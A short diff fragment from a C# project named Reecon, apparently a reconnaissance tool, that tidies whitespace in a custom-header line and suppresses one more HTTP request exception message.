             // Custom Header
             if (CustomHeader != null)
             {
-                request.Headers.Add(CustomHeader.Split(':')[0],  CustomHeader.Split(':')[1]);
+                request.Headers.Add(CustomHeader.Split(':')[0], CustomHeader.Split(':')[1]);
             }
 
             HttpStatusCode statusCode;
@@ -2807,11 +2556,13 @@ namespace Reecon
                         toReturn = readStream.ReadToEnd();
                     }
                 }
+
                 return (toReturn, statusCode);
             }
             catch (HttpRequestException hrex)
             {
-                if (hrex.Message != "The SSL connection could not be established, see inner exception.")
+                if (hrex.Message != "The SSL connection could not be established, see inner exception." && // Weird TLS Issue
+                    hrex.Message != "An error occurred while sending the request.") // Not actually a Web Server
                 {
                     Console.WriteLine($"Hell knows what happened here - hrex: {hrex.Message}");
                 }
